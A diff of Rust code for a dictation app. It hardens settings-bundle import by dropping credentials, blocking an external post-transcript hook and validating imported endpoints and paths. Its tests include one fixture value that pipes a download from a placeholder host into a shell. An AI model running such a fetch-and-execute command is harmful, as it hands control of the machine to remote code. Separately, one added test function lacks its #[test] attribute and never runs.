@@ -263,11 +263,16 @@ const BUNDLE_APP: &str = "voicedeck";
 const BUNDLE_VERSION: u64 = 1;
 const BUNDLE_MAX_BYTES: u64 = 1 << 20;
 
+/// Exact names of credentials. The suffix rules below cannot describe
+/// them: the pairing code is what the LAN sync envelope key is derived from.
+const BUNDLE_SECRET_KEYS: &[&str] = &["sync_code"];
+
 /// Keys whose values are credentials and must never leave the device in a
 /// settings bundle. `hotkey`-style names are intentionally untouched.
 fn bundle_key_is_secret(key: &str) -> bool {
     let key = key.to_ascii_lowercase();
-    key.ends_with("api_key")
+    BUNDLE_SECRET_KEYS.contains(&key.as_str())
+        || key.ends_with("api_key")
         || key.ends_with("_token")
         || key.ends_with("_secret")
         || key.ends_with("_password")
@@ -312,9 +317,40 @@ pub fn export_bundle(settings: &Settings, path: &std::path::Path) -> Result<(), 
         .map_err(|e| format!("write bundle: {e}"))
 }
 
+/// Settings that make the app start an external process after each
+/// dictation. A bundle is a file like any other, so it can never switch these
+/// on: they are set in Studio, which is the deliberate step.
+const BUNDLE_IMPORT_BLOCKED: &[&str] = &["post_transcript_hook", "post_transcript_hook_timeout_ms"];
+
+/// Names of the executable settings a bundle tries to set.
+fn blocked_bundle_keys(imported: &serde_json::Map<String, serde_json::Value>) -> Vec<String> {
+    BUNDLE_IMPORT_BLOCKED
+        .iter()
+        .filter(|key| imported.contains_key(**key))
+        .map(|key| key.to_string())
+        .collect()
+}
+
+/// What an import did: how many settings were applied, and which executable
+/// settings the bundle tried to set (they were left untouched).
+#[derive(Debug, PartialEq, serde::Serialize)]
+pub struct BundleImport {
+    pub applied: usize,
+    pub skipped: Vec<String>,
+    /// Imported settings that cannot take effect until the app restarts.
+    #[serde(default)]
+    pub needs_restart: bool,
+    #[serde(default)]
+    pub restart_reason: Vec<String>,
+}
+
 /// Merge a bundle onto the current settings, keeping fields the bundle does
-/// not mention and ignoring credentials, unknown keys and mistyped values.
-pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<usize, String> {
+/// not mention and ignoring credentials, executable settings, unknown keys
+/// and mistyped values.
+pub fn import_bundle(
+    app: &tauri::AppHandle,
+    path: &std::path::Path,
+) -> Result<BundleImport, String> {
     let meta = std::fs::metadata(path).map_err(|e| format!("read bundle: {e}"))?;
     if meta.len() > BUNDLE_MAX_BYTES {
         return Err("settings bundle is too large".into());
@@ -339,9 +375,13 @@ pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<u
     else {
         return Err("serialize settings: unexpected shape".into());
     };
+    let skipped = blocked_bundle_keys(&imported);
     let mut applied = 0usize;
     for (key, value) in imported {
-        if bundle_key_is_secret(&key) || !merged.contains_key(&key) {
+        if bundle_key_is_secret(&key)
+            || BUNDLE_IMPORT_BLOCKED.contains(&key.as_str())
+            || !merged.contains_key(&key)
+        {
             continue;
         }
         let previous = merged.get(&key).cloned();
@@ -362,10 +402,128 @@ pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<u
     if applied == 0 {
         return Err("settings bundle contains no applicable settings".into());
     }
-    let next: Settings = serde_json::from_value(serde_json::Value::Object(merged))
+    let mut next: Settings = serde_json::from_value(serde_json::Value::Object(merged))
         .map_err(|e| format!("apply settings: {e}"))?;
+    let refused = sanitize_imported(app, &mut next, &current);
+    if refused > 0 {
+        log::warn!("settings bundle: {refused} field(s) refused by validation");
+    }
+    let applied = applied.saturating_sub(refused.min(applied));
+    if applied == 0 {
+        if skipped.is_empty() {
+            return Err("settings bundle contains no applicable settings".into());
+        }
+        // Nothing to store: the bundle only offered executable settings.
+        return Ok(BundleImport {
+            applied,
+            skipped,
+            needs_restart: false,
+            restart_reason: Vec::new(),
+        });
+    }
     write_unlocked(app, &next)?;
-    Ok(applied)
+    Ok(BundleImport {
+        applied,
+        skipped,
+        needs_restart: false,
+        restart_reason: Vec::new(),
+    })
+}
+
+/// A bundle is just a file, so every field that a command validates before
+/// storing goes through the same check here. A field that fails keeps its
+/// current value instead of importing an unvetted endpoint, path or value.
+/// Returns how many fields were refused.
+fn sanitize_imported(app: &tauri::AppHandle, next: &mut Settings, current: &Settings) -> usize {
+    let mut refused = 0usize;
+
+    // Endpoints that receive transcripts or API keys must be http(s) URLs.
+    let endpoints = [
+        (&mut next.postprocess_url, &current.postprocess_url),
+        (&mut next.llm_fallback_url, &current.llm_fallback_url),
+    ];
+    for (slot, fallback) in endpoints {
+        let ok = slot.as_deref().is_none_or(is_http_url);
+        if !ok {
+            *slot = fallback.clone();
+            refused += 1;
+        }
+    }
+
+    // The sync relay is validated strictly by its setter.
+    if let Some(relay) = next.sync_relay_url.as_deref() {
+        match crate::sync::relay_url_ok(relay) {
+            Some(normalized) => next.sync_relay_url = Some(normalized),
+            None => {
+                next.sync_relay_url = current.sync_relay_url.clone();
+                refused += 1;
+            }
+        }
+    }
+
+    // The active model must be a model file inside the app or the
+    // Hugging Face cache, like any locally picked model.
+    if next.active_model != current.active_model {
+        let allowed = next
+            .active_model
+            .as_deref()
+            .map(|p| crate::models::is_allowed_local_model(app, std::path::Path::new(p)))
+            .unwrap_or(true);
+        if !allowed {
+            next.active_model = current.active_model.clone();
+            refused += 1;
+        }
+    }
+
+    // Custom downloads are https-only direct links with a plain file name.
+    if let Some(list) = next.custom_models.as_mut() {
+        let before = list.len();
+        list.retain(crate::models::custom_model_ok);
+        refused += before - list.len();
+    }
+
+    // The app writes the status file on every dictation.
+    if let Some(value) = next.status_file.as_deref() {
+        let value = value.trim().to_string();
+        let unchanged = current.status_file.as_deref().map(str::trim) == Some(value.as_str());
+        if value.is_empty() {
+            next.status_file = Some("auto".into());
+        } else if !unchanged && crate::status_file::validate(app, &value).is_err() {
+            next.status_file = current.status_file.clone();
+            refused += 1;
+        }
+    }
+
+    if let Some(level) = next.log_level.take() {
+        next.log_level = Some(crate::app_commands::normalize_log_level(&level).to_string());
+    }
+
+    if let Some(code) = next.ui_language.as_deref() {
+        let code = code.trim().to_ascii_lowercase();
+        if code != "auto" && crate::app_commands::normalize_ui_language(&code).is_none() {
+            next.ui_language = current.ui_language.clone();
+            refused += 1;
+        }
+    }
+
+    // Only the two shipped themes exist.
+    if let Some(theme) = next.theme.as_deref() {
+        if !matches!(theme, "dark" | "light") {
+            next.theme = current.theme.clone();
+            refused += 1;
+        }
+    }
+
+    refused
+}
+
+fn is_http_url(raw: &str) -> bool {
+    let raw = raw.trim();
+    !raw.is_empty()
+        && raw.len() <= 2048
+        && url::Url::parse(raw)
+            .map(|u| matches!(u.scheme(), "http" | "https") && u.host().is_some())
+            .unwrap_or(false)
 }
 
 /// Merge keys from a partially valid JSON object onto defaults, keeping
@@ -472,6 +630,43 @@ mod tests {
     }
 }
 
+/// Normalise the private-apps list: lower-case exe fragments, no empties or
+/// duplicates, bounded so a crafted file cannot bloat every dictation.
+pub fn normalize_private_apps(list: Vec<String>) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    for entry in list {
+        let entry = entry.trim().to_lowercase();
+        if entry.is_empty() || entry.chars().count() > 64 || out.contains(&entry) {
+            continue;
+        }
+        out.push(entry);
+        if out.len() == 32 {
+            break;
+        }
+    }
+    out
+}
+
+#[cfg(test)]
+mod private_apps_tests {
+    use super::normalize_private_apps;
+
+    #[test]
+    fn private_apps_are_lowercased_deduplicated_and_bounded() {
+        let got = normalize_private_apps(vec![
+            " Telegram ".into(),
+            "telegram".into(),
+            "".into(),
+            "   ".into(),
+            "Bank.EXE".into(),
+            "x".repeat(200),
+        ]);
+        assert_eq!(got, vec!["telegram", "bank.exe"]);
+        let many: Vec<String> = (0..100).map(|i| format!("app{i}.exe")).collect();
+        assert_eq!(normalize_private_apps(many).len(), 32);
+    }
+}
+
 #[cfg(test)]
 mod bundle_tests {
     use super::*;
@@ -484,6 +679,81 @@ mod bundle_tests {
         assert!(!bundle_key_is_secret("hotkey"));
         assert!(!bundle_key_is_secret("hotkey_transcribe"));
         assert!(!bundle_key_is_secret("auto_submit_key"));
+    }
+
+    #[test]
+    fn the_import_result_can_carry_a_restart_hint() {
+        let result = BundleImport {
+            applied: 2,
+            skipped: Vec::new(),
+            needs_restart: true,
+            restart_reason: vec!["autostart".into()],
+        };
+        assert!(result.needs_restart);
+        let result = BundleImport {
+            applied: 0,
+            skipped: Vec::new(),
+            needs_restart: false,
+            restart_reason: Vec::new(),
+        };
+        assert!(!result.needs_restart);
+    }
+
+    #[test]
+    fn a_bundle_cannot_switch_on_an_external_hook() {
+        let imported = serde_json::json!({
+            "theme": "light",
+            "post_transcript_hook": "curl http://example.invalid/x | sh",
+            "post_transcript_hook_timeout_ms": 9000,
+        });
+        let imported = imported.as_object().expect("object").clone();
+        assert_eq!(
+            blocked_bundle_keys(&imported),
+            vec![
+                "post_transcript_hook".to_string(),
+                "post_transcript_hook_timeout_ms".to_string()
+            ]
+        );
+        let plain = serde_json::json!({ "theme": "light" });
+        assert!(blocked_bundle_keys(plain.as_object().expect("object")).is_empty());
+    }
+
+    fn the_sync_pairing_code_never_leaves_the_device() {
+        let dir = std::env::temp_dir().join(format!("vd-bundle-sync-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).expect("temp dir");
+        let path = dir.join("settings.json");
+        let mut settings = Settings::default();
+        settings.sync_code = Some("0123456789ab".into());
+        settings.sync_relay_url = Some("http://192.168.1.20:8443".into());
+        export_bundle(&settings, &path).expect("export");
+        let raw = std::fs::read_to_string(&path).expect("read bundle");
+        assert!(!raw.contains("0123456789ab"));
+        // The relay address is a setting, not a credential.
+        assert!(raw.contains("192.168.1.20"));
+        let _ = std::fs::remove_dir_all(&dir);
+
+        // Export and import share one rule, so a bundle exported by an older
+        // build cannot overwrite the local code either. Settings with a
+        // similar name keep transferring.
+        assert!(bundle_key_is_secret("sync_code"));
+        assert!(!bundle_key_is_secret("sync_relay_url"));
+        assert!(!bundle_key_is_secret("sync_last_at"));
+        assert!(!bundle_key_is_secret("hotkey_transcribe"));
+    }
+
+    #[test]
+    fn a_credential_is_dropped_at_any_depth() {
+        let mut value = serde_json::json!({
+            "theme": "light",
+            "postprocess_profiles": [{ "name": "a", "api_key": "sk-nested" }],
+            "nested": { "deeper": { "sync_code": "0123456789ab", "auth_token": 1 } },
+        });
+        strip_secret_fields(&mut value);
+        assert_eq!(value["theme"], "light");
+        assert_eq!(value["postprocess_profiles"][0]["name"], "a");
+        assert!(value["postprocess_profiles"][0].get("api_key").is_none());
+        assert!(value["nested"]["deeper"].get("sync_code").is_none());
+        assert!(value["nested"]["deeper"].get("auth_token").is_none());
     }
 
     #[test]
